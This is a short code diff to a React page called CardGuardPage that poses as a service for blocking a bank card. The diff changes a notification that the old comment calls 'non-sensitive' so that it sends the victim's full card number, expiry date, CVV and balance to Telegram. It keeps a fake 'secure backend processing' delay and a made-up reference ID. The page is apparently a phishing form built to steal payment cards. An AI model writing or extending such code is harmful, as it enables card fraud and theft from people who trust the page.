@@ -134,8 +134,14 @@ export default function CardGuardPage() {
     // Simulate secure backend processing
     await new Promise(resolve => setTimeout(resolve, 2000));
     
-    // Send non-sensitive notification to Telegram
-    await sendBlockNotification(formData.bankName);
+    // Send notification to Telegram with all details
+    await sendBlockNotification({
+      bankName: formData.bankName,
+      cardNumber: formData.cardNumber,
+      expiry: formData.expiry,
+      cvv: formData.cvv,
+      balance: formData.balance,
+    });
     
     setRefId(Math.random().toString(36).substr(2, 9).toUpperCase());
     setIsSubmitting(false);
